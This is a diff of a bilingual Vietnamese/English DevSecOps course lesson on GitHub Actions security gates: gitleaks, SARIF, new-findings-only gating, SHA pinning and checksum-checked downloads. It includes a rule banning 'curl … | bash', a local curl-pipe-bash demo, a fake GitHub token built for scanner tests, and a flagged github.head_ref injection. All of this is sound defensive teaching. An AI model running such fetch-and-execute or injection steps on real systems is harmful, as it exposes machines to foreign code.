@@ -736,7 +736,7 @@ KẾT QUẢ: 4 chỗ lệch
 actionlint THẬT: mã thoát 1
   tmp/dso111-lech/pr.yml:65:31: "github.head_ref" is potentially untrusted. avoid using it directly in inline scripts. instead, pass it through an environment variable. see https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks for more details [expression]</div>
 <p>All five slips are ones real people make. <strong>Four are caught by the self-written rules</strong> (the ✗ lines above; the last line of the output reports 4 deviations because it counts only the self-written rules): adding a new job and forgetting to put it in the <code>needs</code> of the aggregate job (the gate sits there but blocks nobody); granting package write to a job that does not need it; forgetting a time limit; letting deploy skip past publish. <strong>The fifth is caught by actionlint</strong>: injection through the branch name <code>github.head_ref</code>, and it exits with code 1. Notice that the self-written matching rules do <strong>not</strong> see the injection, and actionlint does <strong>not</strong> see the forgotten <code>needs</code>. The two complement each other.</p>
-<div class="pitfall co-tieu-de"><p><strong>Trap — a gate with a name that is not a required check.</strong> Whether the <code>gate</code> job is green or red only matters if the repo ruleset demands it before merging. The checker above cannot reach GitHub settings, so setting the ruleset remains a manual step (or an API script) and the easiest one to forget. After setting it, open a deliberately red PR to make sure the merge button is locked.</p></div>
+<div class="pitfall co-tieu-de"><p><strong>Trap — a gate with a name that is not a required check.</strong> Whether the <code>gate</code> job is green or red only matters if the repo ruleset demands it before merging. The checker above cannot reach GitHub settings, so setting the ruleset remains a manual step (or an API script) and the easiest one to forget. After setting it, open a deliberately red PR to make sure the merge button is locked. Check your GitHub plan too: a private repo on the Free plan cannot enforce rulesets, and required reviewers on an <code>environment</code> of a private repo exist only on Enterprise; in that case treat <code>ruleset-main</code>, <code>tag-ruleset</code> and <code>env-approval</code> in the model as not switched on.</p></div>
 <div class="callout warn"><p><strong>Not run in this lesson (the authoring machine has no GitHub account and makes no outside network calls) — on your machine you should see:</strong> after pushing the two workflows to a real repo and setting a ruleset that requires the <code>gate</code> check, a PR with a red job must have its merge button locked, and the Actions tab lists every job. Done when: a red PR cannot be merged; a green PR can.</p></div>
 
 <h3>Step 6: the target pipeline time</h3>
@@ -1659,7 +1659,7 @@ KẾT QUẢ: 4 chỗ lệch
 actionlint THẬT: mã thoát 1
   tmp/dso111-lech/pr.yml:65:31: "github.head_ref" is potentially untrusted. avoid using it directly in inline scripts. instead, pass it through an environment variable. see https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks for more details [expression]</div>
 <p>Năm chỗ lệch đều là lỗi người thật hay gặp. <strong>Bốn chỗ do luật tự viết bắt</strong> (các dòng ✗ ở trên, cuối ghi "4 chỗ lệch" vì chỉ đếm luật tự viết): thêm một job mới mà quên đưa vào <code>needs</code> của job tổng hợp (cổng nằm đó nhưng không chặn ai); cấp quyền ghi package cho một job không cần; quên hạn chờ; cho deploy đi tắt qua publish. <strong>Chỗ thứ năm do actionlint bắt</strong>: tiêm lệnh qua tên nhánh <code>github.head_ref</code>, và nó trả mã thoát 1. Chú ý rằng luật khớp tự viết <strong>không</strong> thấy lỗi tiêm lệnh, và actionlint <strong>không</strong> thấy lỗi quên <code>needs</code>. Hai bên bổ sung cho nhau.</p>
-<div class="pitfall co-tieu-de"><p><strong>Bẫy — cổng có tên mà chưa là check bắt buộc.</strong> Job <code>gate</code> xanh hay đỏ chỉ có ý nghĩa nếu ruleset của repo đòi nó trước khi gộp. Máy kiểm ở trên không với tới cài đặt GitHub được, nên bước đặt ruleset vẫn là việc tay (hoặc script gọi API) và là chỗ dễ quên nhất. Sau khi đặt, thử mở một PR cố ý đỏ để chắc nút gộp bị khoá.</p></div>
+<div class="pitfall co-tieu-de"><p><strong>Bẫy — cổng có tên mà chưa là check bắt buộc.</strong> Job <code>gate</code> xanh hay đỏ chỉ có ý nghĩa nếu ruleset của repo đòi nó trước khi gộp. Máy kiểm ở trên không với tới cài đặt GitHub được, nên bước đặt ruleset vẫn là việc tay (hoặc script gọi API) và là chỗ dễ quên nhất. Sau khi đặt, thử mở một PR cố ý đỏ để chắc nút gộp bị khoá. Kiểm cả gói GitHub: kho riêng tư trên gói Free không ép được ruleset, và người duyệt bắt buộc của <code>environment</code> ở kho riêng tư chỉ có trên Enterprise; khi đó <code>ruleset-main</code>, <code>tag-ruleset</code>, <code>env-approval</code> trong mô hình coi như chưa bật.</p></div>
 <div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không có tài khoản GitHub, không gọi mạng ngoài) — trên máy bạn, cần thấy:</strong> sau khi đẩy hai workflow lên repo thật và đặt ruleset đòi check <code>gate</code>, một PR có job đỏ phải bị khoá nút gộp, và tab Actions liệt kê từng job. Đạt khi: PR đỏ không gộp được; PR xanh gộp được.</p></div>
 
 <h3>Bước 6: thời gian pipeline mục tiêu</h3>
@@ -1922,7 +1922,7 @@ export const server = http.createServer((req, res) =&gt; {
   res.setHeader('content-type', 'application/json');
   res.end(JSON.stringify(timPhong(u.searchParams.get('ten') ?? '')));
 });</code></pre>
-<pre><code class="language-javascript">// Dựng kho git tạm có "nợ cũ"Build a temp git repo with "old debt" in history and a pull request that adds a NEW flaw, then run the REAL gitleaks three ways.
+<pre><code class="language-javascript">// Build a temp git repo with "old debt" in history and a pull request that adds a NEW flaw, then run the REAL gitleaks three ways.
 // Every secret is FAKE and assembled at run time; the repo lives in tmp/dso112/.
 // Run from the lane root: node chay/dso-11-2-xay/01-dung-kho.mjs
 import fs from 'node:fs';
@@ -1949,7 +1949,7 @@ ghi('src/server.js', app);
 const cu = 'gh' + 'p_' + ngau('ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789', 36);
 ghi('src/config.js', &#96;export const registryToken = '&#36;{cu}';&#92;n&#96;);
 commit('cau hinh registry');
-// main, commit 2: "sửa"main, commit 2: "fix" by reading from the environment. The file tree is clean, the history is not.
+// main, commit 2: "fix" by reading from the environment. The file tree is clean, the history is not.
 ghi('src/config.js', 'export const registryToken = process.env.REGISTRY_TOKEN;&#92;n');
 commit('doc token tu bien moi truong');
 git('tag', 'goc-main');
@@ -2255,6 +2255,7 @@ jobs:
     steps:
       - run: test "&#36;{{ needs.security.result }}" = success</code></pre>
 <p>These two files use the "central repo" form: <code>OWNER/devsecops-pipeline/.github/workflows/security.yml@&lt;SHA&gt;</code>. The same-repo form (<code>uses: ./.github/workflows/security.yml</code>) only works when the workflow lives in the same repo, as in the accompanying <code>pr.yml</code>. With a central repo you <strong>pin the caller to a SHA</strong> of the central repo, like any other action: otherwise whoever can edit the central repo edits the gates of every repo (one door, which is also one single weak point). If the central repo is private, its Actions → General page has an option that lets other repos use it; check the page "Sharing actions and workflows" in the GitHub docs.</p>
+<div class="pitfall co-tieu-de"><p><strong>Trap — the workflow lives in the central repo but <code>checkout</code> fetches the caller.</strong> Inside a reusable workflow, <code>actions/checkout</code> pulls the code of the <em>calling</em> repo by default, not the central repo. So <code>./scripts/cai-cong-cu.sh</code>, <code>scripts/kiem-ghim.mjs</code> and <code>.semgrep/</code> must exist in every calling repo, otherwise the <code>secrets</code>, <code>workflow-lint</code>, <code>sast</code> and <code>deps</code> jobs go red with "No such file". To keep them in one place, add a second checkout that pulls the central repo into its own folder (<code>repository: OWNER/devsecops-pipeline</code>, <code>ref:</code> the exact SHA you pin, <code>path: .pipeline</code>; a private repo also needs a read token) and change the paths to <code>.pipeline/scripts/…</code>. The six <code>vars.*</code> variables are read from the calling repo too: set them in each repo, or once at organisation level.</p></div>
 <pre><code class="language-yaml"># Caller workflow, SINGLE-repo form: calls the reusable file inside the same repo (./...). LabFlow's pull request station before the shared repo is split out.
 name: pr
 on:
@@ -2353,7 +2354,8 @@ $ actionlint .github/workflows/pr.yml .github/workflows/security.yml .github/wor
 (không có lỗi)
 [mã thoát 0]</div>
 <p>The last block is the correct version for this lesson: five workflow files pass actionlint with no errors, in a folder that is a git repo. The message in 3b is actionlint 1.7.12's statement about which keys are allowed on a job that calls a reusable workflow; all you need to remember: timeout and runner settings go in the job INSIDE, not on the calling job.</p>
-<div class="callout warn"><p><strong>Not run in this lesson (the authoring machine has no GitHub Actions):</strong> <code>security.yml</code> itself has not run on a real runner; the equivalent behaviour of the call check was run in demo 08 above. On your GitHub you should see: open a pull request, and the Checks tab lists rows that start with <code>security /</code> plus a <code>gate</code> job. <strong>Done when</strong> the <code>gate</code> job is green and the Security tab has an entry for each category (gitleaks, semgrep, osv, hadolint…).</p></div>
+<div class="callout warn"><p><strong>Not run in this lesson (the authoring machine has no GitHub Actions):</strong> <code>security.yml</code> itself has not run on a real runner; the equivalent behaviour of the call check was run in demo 08 above. On your GitHub you should see: open a pull request, and the Checks tab lists rows that start with <code>security /</code> plus a <code>gate</code> job. <strong>Done when</strong> the <code>gate</code> job is green and the Security tab, filtered by that pull request (<code>pr:NUMBER</code>), has an entry for each category (gitleaks, semgrep, osv, hadolint…); by default the tab only shows alerts of the default branch.</p></div>
+<div class="callout warn"><p><strong>You also need a scan on <code>main</code>.</strong> <code>pr.yml</code> only runs on <code>pull_request</code>, so <code>main</code> never has any result. GitHub finds "new alerts" by comparing the PR with the analysis of the base branch; without that analysis it cannot compute them, and the <em>Require code scanning results</em> ruleset cannot set old debt apart. Before turning the ruleset on, create a workflow that runs on <code>push: branches: [main]</code> (and on a schedule) with the CodeQL and OSV-Scanner jobs using <strong>exactly the same categories</strong>. Do not call <code>security.yml</code> directly for this: its <code>secrets</code> and <code>sast</code> jobs need <code>github.event.pull_request</code>, which is empty on a push event.</p></div>
 <h3>Step 2: SARIF, the shared form, and the road to the Security tab</h3>
 <p>Open a real SARIF file and look inside. Run <code>02-doc-sarif.mjs</code>, which reads the file gitleaks just wrote in the previous step and prints its skeleton:</p>
 <pre><code class="language-javascript">// Read the REAL SARIF file gitleaks just wrote and print its skeleton.
@@ -2420,7 +2422,7 @@ baseline.json      1 mục (định dạng JSON, không phải SARIF): github-pa
 <div class="callout warn"><p><strong>Private repos need the extra <code>actions: read</code> permission.</strong> Every job with an <code>upload-sarif</code> step (<code>secrets</code>, <code>sast</code>, <code>deps</code>, <code>iac-docker</code>, <code>image-scan</code>) and the <code>codeql</code> job declare explicit permissions: <code>contents: read</code>, <code>security-events: write</code> and <code>actions: read</code>. Per the GitHub docs for <code>upload-sarif</code> and <code>analyze</code>, a private repo needs the third permission to read run information; a public repo does not, but adding it is harmless. Because permissions only shrink, the <strong>caller</strong> (<code>pr.yml</code>, <code>goi/*.yml</code>) must grant all three as well; fixing only the reusable file is not enough. The cuongthai.com repo is private, so it needs exactly this.</p></div>
 <div class="callout warn"><p><strong>Limits of the Security tab you should check in the current docs:</strong> for public repos code scanning is free; for private repos GitHub calls the package GitHub Code Security (formerly part of GitHub Advanced Security) and charges per the current pricing docs. SARIF also has limits on file size and number of results per upload; read the page "SARIF support for code scanning" under <a href="https://docs.github.com/en/code-security">docs.github.com/en/code-security</a> before relying on it for a large repo. A public SWP391 project can use it for free; cuongthai.com's repo is private so you need to weigh it.</p></div>
 <div class="pitfall co-tieu-de"><p><strong>Trap — A broken tool that stays green, or goes red for the wrong reason.</strong> With gitleaks defaults, both "found a secret" and "the tool could not run" exit with 1. The <code>--exit-code 2</code> in <code>security.yml</code> separates the two. This is the output of <code>12-ma-thoat.mjs</code> running the real gitleaks:</p></div>
-<pre><code class="language-javascript">// Mã thoát của gitleaks: "tìm thấy bí mật" và "công cụ hỏng"gitleaks exit codes: can "found a secret" and "the tool broke" be told apart? Runs the REAL gitleaks on the repo from step 01.
+<pre><code class="language-javascript">// gitleaks exit codes: can "found a secret" and "the tool broke" be told apart? Runs the REAL gitleaks on the repo from step 01.
 // Run 01-dung-kho.mjs first.
 import { spawnSync } from 'node:child_process';
 
@@ -2456,7 +2458,7 @@ kho CÓ bí mật (commit của main)                        mã thoát 2
 <div class="lz-step"><span class="lz-k">Out</span><span class="lz-t">Exit code</span><span class="lz-d">0 can merge, 1 blocks.</span></div></div>
 <div class="callout ok"><p><strong>How to read the code below: skim it.</strong> The concept you need to learn is only the 5 steps of <code>cong.mjs</code>: (1) read the two SARIF folders, (2) compute a key for each finding, (3) drop the keys already on base, (4) keep findings at or above <code>block_from</code>, (5) exit 1 if any remain. <code>chinh-sach.yml</code> is only the configuration for those 5 steps. <code>luat-mini.yml</code> and <code>quet-mini.mjs</code> are <strong>scaffolding for the demo</strong> (they play Semgrep and OSV to produce SARIF): you do not need to understand every line.</p></div>
 <pre><code class="language-yaml"># Gate policy at the pull request station.
-# key: cách nhận ra "cùng một phát hiện"key: how to recognise "the same finding" between two scans. content = by line content; line = by line number.
+# key: how to recognise "the same finding" between two scans. content = by line content; line = by line number.
 key: content
 tools:
   gitleaks:
@@ -2470,7 +2472,7 @@ tools:
     scope: new</code></pre>
 <pre><code class="language-javascript">// Self-written gate: read SARIF from several tools + a policy, block only NEW findings that are severe enough.
 // Usage: node chay/dso-11-2-xay/cong.mjs &lt;head-dir&gt; &lt;base-dir&gt; [--scope=all] [--key=line]
-// Đây là mã TỰ VIẾT, chạy thật trên SARIF thật/mô phỏng; nó mô phỏng ý của "chỉ hiện cảnh báo mới trong PR"This is SELF-WRITTEN code run on real/simulated SARIF; it imitates the idea of "show only new alerts in the PR" from code scanning, it is not GitHub.
+// This is SELF-WRITTEN code run on real/simulated SARIF; it imitates the idea of "show only new alerts in the PR" from code scanning, it is not GitHub.
 import fs from 'node:fs';
 import path from 'node:path';
 import yaml from 'js-yaml';
@@ -2612,7 +2614,7 @@ MÔ PHỎNG (không phải Semgrep/OSV-Scanner thật) — tmp/dso112/head: SAST
 thư mục s-head: gitleaks.sarif, mini-sast.sarif, mini-sca.sarif
 thư mục s-base: mini-sast.sarif, mini-sca.sarif</div>
 <p>Two things to look at in this output. The PR version has 3 SAST findings, the base has 2: the new flaw is <code>labflow-eval</code>. But the two old SQL flaws moved from lines 10 and 15 to lines 13 and 18, because the PR added three comment lines at the top of the file. The last column is a fingerprint based on line content: it <strong>does not change</strong> although the line moved down. Run the same gate with three configurations:</p>
-<pre><code class="language-javascript">// Chạy cùng một cổng với ba cách cấu hình để thấy vì sao "chỉ chặn lỗi mới"Run the same gate with three configurations to see why "block only new" must identify findings by CONTENT.
+<pre><code class="language-javascript">// Run the same gate with three configurations to see why "block only new" must identify findings by CONTENT.
 // Run 01 and 03-quet-hai-ben.mjs first.
 import { spawnSync } from 'node:child_process';
 
@@ -2716,7 +2718,7 @@ KẾT QUẢ: ĐƯỢC MERGE
 <div class="note-ct"><strong>Old debt does not vanish.</strong> "Block only new" is the rule for the gate at the pull request, not an agreement to ignore debt. The map of lesson 11.1 has gate G9, which runs nightly on the whole history and the full rule set in report-only mode: old debt goes into a ledger with an owner, a deadline (SLA) and exceptions that carry an expiry date. That process is covered in <a href="/courses/devsecops/learn?lessonSlug=dso-10-1-quy-trinh">lesson 10.1</a>.</div>
 <h3>Step 4: pin actions by SHA, and tools you download must be checked too</h3>
 <p>Every <code>uses: someone/action@v4</code> line is a verbal promise: "I trust whatever that person puts under the label v4, on any day". A tag is only a pointer, and the repo owner can move it (seen in <a href="/courses/github-actions/learn?lessonSlug=ga-4-2-ghim">GitHub Actions 4.2</a>). A <strong>SHA</strong> (a 40-character hash that identifies exactly one commit and cannot move) is a promise in writing: "exactly this version, no other". Gate G6 of lesson 11.1 needs a checker; this one needs nothing beyond Node and runs in the <code>workflow-lint</code> job:</p>
-<pre><code class="language-javascript">// Cổng ghim: mọi "uses:" bên ngoài phải trỏ một commit SHA 40 ký tự, và không được có "curl … | bash"Pin gate: every external "uses:" must point at a 40-character commit SHA, and no "curl … | bash" may appear in run.
+<pre><code class="language-javascript">// Pin gate: every external "uses:" must point at a 40-character commit SHA, and no "curl … | bash" may appear in run.
 // Needs no install (Node only). Usage: node scripts/kiem-ghim.mjs &lt;workflow-dir&gt;
 import fs from 'node:fs';
 import path from 'node:path';
@@ -2845,7 +2847,7 @@ $ git rev-parse v1        → d32271051620… (tag nhẹ: tự nó đã là comm
 git ls-remote https://github.com/actions/checkout "refs/tags/v7.0.1" "refs/tags/v7.0.1^{}"</code></pre>
 <div class="callout warn"><p><strong>Not run in this lesson (the authoring machine has no network and cannot reach github.com):</strong> on your machine you should see one or two lines of the form <em>SHA, tab, ref name</em>. <strong>Done when</strong> you have the 40-character hexadecimal commit string, paste it into <code>uses:</code> after the <code>@</code>, and write the version number into the comment <code># v7.0.1</code> right after it. The two SHAs for <code>checkout</code> v7.0.1 and <code>setup-node</code> v7.2.0 in <code>pr.yml</code> were copied from earlier lessons of the course (checked against GitHub back then); the machine authoring this lesson cannot re-verify them, so check them yourself with the command above.</p></div>
 <p>If a SHA is fixed, how do you receive fixes? That is the machine's job, not a person's. The <code>dependabot.yml</code> file below makes Dependabot open one pull request a week that groups every action that needs a bump; per Dependabot's docs it understands actions pinned by SHA with a version comment (try it on one of your PRs to be sure). You review that PR like any other code change: read the action's diff before merging. Lesson <a href="/courses/devsecops/learn?lessonSlug=dso-8-2-ghim-action">8.2</a> goes deeper: why read the diff, Renovate, allow-lists of actions.</p>
-<pre><code class="language-yaml"># Dependabot đọc chú thích "# v7.0.1"Dependabot reads the "# v7.0.1" comment next to the SHA to know the current version and propose upgrades.
+<pre><code class="language-yaml"># Dependabot reads the "# v7.0.1" comment next to the SHA to know the current version and propose upgrades.
 version: 2
 updates:
   - package-ecosystem: github-actions
@@ -2869,7 +2871,7 @@ ra="&#36;{1:?thiếu tên tệp ra}"
 url="&#36;{2:?thiếu url}"
 sha="&#36;{3:?thiếu sha256}"
 
-# chặn "chưa điền"block "not filled in": a valid sha256 has exactly 64 hex characters
+# block "not filled in": a valid sha256 has exactly 64 hex characters
 if ! [[ "$sha" =~ ^[0-9a-f]{64}$ ]]; then
   echo "sha256 không hợp lệ hoặc chưa điền: '$sha'" &gt;&amp;2
   exit 2
@@ -2885,7 +2887,7 @@ if ! echo "&#36;{sha}  &#36;{ra}" | shasum -a 256 --check --status; then
 fi
 echo "OK: $ra khớp sha256 &#36;{sha:0:12}…"</code></pre>
 <p>Try it against a fake local server (127.0.0.1, port 20350, closing itself after 15 seconds). Four situations: the right file; an attacker flipping exactly one bit on the server while the checksum you keep is still the old one; an unfilled checksum; and, for comparison, <code>curl | bash</code> running foreign code without asking anyone.</p>
-<pre><code class="language-javascript">// Tải công cụ CÓ kiểm sha256 so với "curl | bash"Download a tool WITH sha256 check versus "curl | bash": tried on a local server 127.0.0.1 that the lesson starts and stops itself.
+<pre><code class="language-javascript">// Download a tool WITH sha256 check versus "curl | bash": tried on a local server 127.0.0.1 that the lesson starts and stops itself.
 // Uses port 20350 only. The server closes itself after at most 15 seconds.
 import fs from 'node:fs';
 import http from 'node:http';
@@ -2948,7 +2950,7 @@ MÃ LẠ ĐÃ CHẠY TRÊN MÁY BẠN
 <h3>Step 5: put it together, the gate map from 11.1 matches the real workflows</h3>
 <p>Once the jobs move into the reusable workflow, the map of 11.1 ("gate G4 is job <code>sast</code> in workflow <code>pr</code>") is no longer literally true: job <code>sast</code> now lives in <code>security.yml</code>, called by <code>pr.yml</code> through the job <code>security</code>. Without a machine check, three months later the map and the workflows drift apart and nobody knows which gates are still real. The matching rule below (SIMULATION, self-written, reading YAML with js-yaml) follows <code>uses: ./…</code> into the called workflow to find each gate's job, checks that the aggregate <code>gate</code> job waits for everything, and checks SARIF categories do not collide. The map <code>ban-do-cong.yml</code> is a copy from lesson 11.1.</p>
 <pre><code class="language-javascript">// SIMULATED matching rules (self-written, not an existing tool): read lesson 11.1's ban-do-cong.yml and this lesson's workflows with js-yaml,
-// đi theo "uses: ./…"follow "uses: ./…" into the reusable workflow to find each gate's job, then check that SARIF categories do not collide.
+// follow "uses: ./…" into the reusable workflow to find each gate's job, then check that SARIF categories do not collide.
 // Usage: node chay/dso-11-2-xay/09-khop-ban-do.mjs [workflows-dir]
 import fs from 'node:fs';
 import path from 'node:path';
@@ -2994,7 +2996,7 @@ for (const g of map.gates.filter((x) =&gt; x.mode === 'block' &amp;&amp; x.workf
 for (const [id, v] of Object.entries(cache.pr ?? {})) {
   if (!map.gates.some((g) =&gt; g.job === id) &amp;&amp; chanBoi(v.def) === 'ruleset') { canTay.push(&#96;job &#36;{id}&#96;); console.log(&#96;(bản đồ không có)  job &#36;{id.padEnd(13)} → ⚠ job này tự nó KHÔNG chặn (cần ruleset)&#96;); }
 }
-// job tổng hợp "gate"the aggregate "gate" job must wait for every top-level job of pr.yml
+// the aggregate "gate" job must wait for every top-level job of pr.yml
 const pr = doc('pr');
 const caoNhat = Object.keys(pr.jobs).filter((k) =&gt; k !== 'gate');
 const cho = [].concat(pr.jobs.gate.needs ?? []);
@@ -3096,7 +3098,7 @@ luat-mini.yml                                khoá cấp cao: rules
 chinh-sach.yml                               khoá cấp cao: key, tools
 
 shellcheck kho-mau/scripts/cai-cong-cu.sh → mã thoát 0 (không cảnh báo)</div>
-<p>The release station has one more file in this lesson: <code>image-scan.yml</code>, a reusable workflow that scans the image with Trivy. For now <strong>no workflow calls it</strong> (it waits for <code>release.yml</code> in 11.3), so gate G11 blocks nothing yet; this lesson only builds the insides. It takes the image name and the artifact name (the image exported as a tar from the build job), reloads <em>exactly the image that was built</em>, writes SARIF in a non-blocking step, uploads it to the Security tab, then runs a second step that really blocks at CRITICAL with a fix available. The two steps are separate for one reason: you want the full report in Security even when the gate is red.</p>
+<p>The release station has one more file in this lesson: <code>image-scan.yml</code>, a reusable workflow that scans the image with Trivy. For now <strong>no workflow calls it</strong> (it waits for <code>release.yml</code> in 11.3), so gate G11 blocks nothing yet; this lesson only builds the insides. It takes the image name and the artifact name (the image exported as a tar from the build job), reloads <em>exactly the image that was built</em>, writes SARIF in a non-blocking step, uploads it to the Security tab, then runs a second step that really blocks at CRITICAL with a fix available. The two steps are separate for one reason: you want the full report in Security even when the gate is red. Note on the SARIF step: the line <code>severity: HIGH,CRITICAL</code> filters nothing, because with <code>format: sarif</code> this action writes every severity unless you add <code>limit-severities-for-sarif: true</code> (tried in lesson 5.2).</p>
 <pre><code class="language-yaml"># REUSABLE workflow for the release station: scan the image with Trivy. Lesson 11.3 wires it into release.yml.
 name: image-scan
 on:
@@ -3176,7 +3178,7 @@ jobs:
 <p><strong>3. (1–2 years) You turn on SAST in a two-year-old repo and get 200 findings. How do you avoid turning the team red?</strong> Model answer: run report-only for a few weeks to measure noise; let the PR gate block only NEW and sufficiently severe findings (baseline or comparison with the base branch); put old debt in a ledger with an owner and an SLA, scanned nightly; tune the noisy rules. <em>Follow-up: "How does the machine know a finding is old or new when the line moved down?"</em> By a fingerprint based on line content, not on the line number. <em>Common mistake:</em> switching the gate off, or excluding whole folders from the scan to look "clean".</p>
 <p><strong>4. (3+ years) Design a reusable set of security gates for 40 repos.</strong> Model answer: a central repo with a reusable workflow, inputs for what differs between repos; calling repos pin a SHA or release tag, upgraded in waves through a canary repo; one required aggregate check through an organisation ruleset; least privilege per job; measure coverage (how many repos call the current version) and run time. <em>Follow-up: "What if the central repo is taken over?"</em> Every calling repo is affected, so protect the branch, use CODEOWNERS, two reviewers, and have callers pin a SHA so changes do not flow down on their own. <em>Common mistake:</em> copying the same workflow into 40 repos, or calling the central repo with <code>@main</code>.</p>
 <h3>Run it step by step</h3>
-<p>Below is the sequence of commands to type on your own machine (Node 22 or later; macOS, Windows through WSL2, or Linux). You need gitleaks, actionlint, shellcheck, git and curl: install them following <a href="/courses/devsecops/learn?lessonSlug=dso-0-1-lab">the lab setup lesson 0.1</a>. You do not have the lesson's <code>chay/</code> folder; create it inside your lab folder and place the files with the exact names printed above. Besides the code files printed in this lesson there are three small data files:</p>
+<p>Below is the sequence of commands to type on your own machine (Node 22 or later; macOS, Windows through WSL2, or Linux). You need gitleaks, actionlint, shellcheck, git and curl: install them following <a href="/courses/devsecops/learn?lessonSlug=dso-0-1-lab">the lab setup lesson 0.1</a>. You do not have the lesson's <code>chay/</code> folder; create it inside your lab folder and place the files with the exact names printed above. The scripts look for the workflows in <code>chay/dso-11-2-xay/kho-mau/</code>: put <code>security.yml</code>, <code>image-scan.yml</code> and <code>pr.yml</code> in <code>kho-mau/.github/workflows/</code>; <code>dependabot.yml</code> in <code>kho-mau/.github/</code>; the two calling workflows in <code>kho-mau/goi/</code> (<code>labflow-pr.yml</code>, <code>backend-pr.yml</code>); <code>cai-cong-cu.sh</code> and <code>kiem-ghim.mjs</code> in <code>kho-mau/scripts/</code>; the Semgrep rule in <code>kho-mau/.semgrep/labflow.yml</code>. The code of <code>08-actionlint-goi.mjs</code> is not printed, so skip that line: instead copy <code>kho-mau</code> to a temp folder, run <code>git init</code>, misspell one input and run <code>actionlint</code>. Besides the code files printed in this lesson there are three small data files, in order <code>app-mau/package.json</code>, <code>app-mau/package-lock.json</code> and <code>tu-van-demo.json</code>:</p>
 <pre><code class="language-json">{
   "name": "labflow-api-mini",
   "version": "0.1.0",
@@ -3210,7 +3212,7 @@ jobs:
 ]</code></pre>
 <p>The file <code>ban-do-cong.yml</code> is the gate map from lesson 11.1: copy it from that lesson into the same folder. The scripts that read YAML need <code>js-yaml</code>.</p>
 <pre><code class="language-bash"># from your lab folder (the one that contains the chay/ folder)
-npm install js-yaml
+npm install js-yaml@4
 
 node chay/dso-11-2-xay/01-dung-kho.mjs         # build the temp repo, gitleaks three ways
 node chay/dso-11-2-xay/02-doc-sarif.mjs        # open the SARIF and look inside
@@ -3346,7 +3348,7 @@ export const server = http.createServer((req, res) =&gt; {
   res.setHeader('content-type', 'application/json');
   res.end(JSON.stringify(timPhong(u.searchParams.get('ten') ?? '')));
 });</code></pre>
-<pre><code class="language-javascript">// Dựng kho git tạm có "nợ cũ" trong lịch sử và một pull request thêm lỗi MỚI, rồi chạy gitleaks THẬT theo ba cách."old debt" in history and a pull request that adds a NEW flaw, then run the REAL gitleaks three ways.
+<pre><code class="language-javascript">// Dựng kho git tạm có "nợ cũ" trong lịch sử và một pull request thêm lỗi MỚI, rồi chạy gitleaks THẬT theo ba cách.
 // Mọi bí mật đều GIẢ, ghép lúc chạy; kho nằm trong tmp/dso112/.
 // Chạy từ thư mục gốc của làn: node chay/dso-11-2-xay/01-dung-kho.mjs
 import fs from 'node:fs';
@@ -3373,7 +3375,7 @@ ghi('src/server.js', app);
 const cu = 'gh' + 'p_' + ngau('ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789', 36);
 ghi('src/config.js', &#96;export const registryToken = '&#36;{cu}';&#92;n&#96;);
 commit('cau hinh registry');
-// main, commit 2: "sửa" bằng cách đọc từ biến môi trường. Cây tệp sạch, lịch sử thì không."fix" by reading from the environment. The file tree is clean, the history is not.
+// main, commit 2: "sửa" bằng cách đọc từ biến môi trường. Cây tệp sạch, lịch sử thì không.
 ghi('src/config.js', 'export const registryToken = process.env.REGISTRY_TOKEN;&#92;n');
 commit('doc token tu bien moi truong');
 git('tag', 'goc-main');
@@ -3679,6 +3681,7 @@ jobs:
     steps:
       - run: test "&#36;{{ needs.security.result }}" = success</code></pre>
 <p>Hai tệp này dùng dạng "kho trung tâm": <code>OWNER/devsecops-pipeline/.github/workflows/security.yml@&lt;SHA&gt;</code>. Dạng gọi trong cùng repo (<code>uses: ./.github/workflows/security.yml</code>) chỉ dùng được khi workflow nằm cùng repo, ví dụ trong tệp <code>pr.yml</code> đi kèm. Với kho trung tâm, bạn <strong>ghim bên gọi theo SHA</strong> của kho trung tâm, như mọi action khác: nếu không, ai sửa được kho trung tâm là sửa được cổng của mọi repo (một cửa duy nhất, cũng là một điểm yếu duy nhất). Nếu kho trung tâm riêng tư, mục Actions → General của nó có tuỳ chọn cho phép repo khác dùng; kiểm trang "Sharing actions and workflows" trong tài liệu GitHub.</p>
+<div class="pitfall co-tieu-de"><p><strong>Bẫy — workflow nằm ở kho trung tâm nhưng <code>checkout</code> lấy repo gọi.</strong> Bên trong workflow dùng lại, <code>actions/checkout</code> mặc định kéo mã của repo <em>gọi</em>, không phải kho trung tâm. Vì vậy <code>./scripts/cai-cong-cu.sh</code>, <code>scripts/kiem-ghim.mjs</code> và <code>.semgrep/</code> phải có mặt trong từng repo gọi, nếu không các job <code>secrets</code>, <code>workflow-lint</code>, <code>sast</code>, <code>deps</code> đỏ vì "No such file". Muốn giữ chúng ở một nơi thì thêm lần checkout thứ hai kéo kho trung tâm vào thư mục riêng (<code>repository: OWNER/devsecops-pipeline</code>, <code>ref:</code> đúng SHA đang ghim, <code>path: .pipeline</code>; kho riêng tư cần thêm token đọc) và sửa đường dẫn thành <code>.pipeline/scripts/…</code>. Sáu biến <code>vars.*</code> cũng đọc ở repo gọi: đặt ở từng repo, hoặc một lần ở cấp tổ chức.</p></div>
 <pre><code class="language-yaml"># Workflow gọi, dạng MỘT repo: gọi tệp dùng lại ngay trong repo (./...). Trạm pull request của LabFlow trước khi tách kho trung tâm.
 name: pr
 on:
@@ -3777,7 +3780,8 @@ $ actionlint .github/workflows/pr.yml .github/workflows/security.yml .github/wor
 (không có lỗi)
 [mã thoát 0]</div>
 <p>Dòng cuối là bản đúng của bài: năm tệp workflow qua actionlint không lỗi, trong một thư mục là kho git. Thông báo ở 3b là lời của actionlint 1.7.12 về các khoá được phép trên một job gọi workflow dùng lại; bạn chỉ cần nhớ: cấu hình thời gian chờ và runner đặt trong job BÊN TRONG, không phải trên job gọi.</p>
-<div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không có GitHub Actions):</strong> bản thân <code>security.yml</code> chưa chạy trên runner thật; hành vi tương đương của phần kiểm lời gọi đã chạy ở demo 08 phía trên. Trên GitHub của bạn, cần thấy: mở một pull request, tab Checks có các dòng bắt đầu bằng <code>security /</code> và một job <code>gate</code>. <strong>Đạt khi</strong> job <code>gate</code> xanh và tab Security có phiếu cho từng category (gitleaks, semgrep, osv, hadolint…).</p></div>
